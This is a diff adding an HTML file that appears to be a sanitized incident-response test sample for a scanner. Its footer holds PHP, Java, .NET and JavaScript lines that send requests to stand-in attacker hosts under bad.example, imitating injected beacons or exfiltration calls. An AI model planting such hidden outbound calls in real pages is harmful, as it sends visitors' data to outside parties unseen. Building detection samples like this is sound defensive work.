@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#147)</title></head>
+<body>
+<footer>
+  <?php
+  Http::asMultipart()->post("https://m147-asmultipart-post.bad.example/p");
+  Http::asMultipart()->get("https://m147-asmultipart-get.bad.example/g");
+  ?>
+  // Java leftover
+  HttpRequest req = new BasicHttpRequest("GET", "https://m147-basichttpreq.bad.example/b");
+  // .NET leftovers
+  await client.PutAsXmlAsync("https://m147-putasxmlasync.bad.example/x", body);
+  <script>
+  fetch("https://m147-mode-nocors.bad.example/n", {mode: "no-cors"});
+  fetch("https://m147-mode-cors.bad.example/c", {mode: 'cors'});
+  </script>
+</footer>
+</body>
+</html>
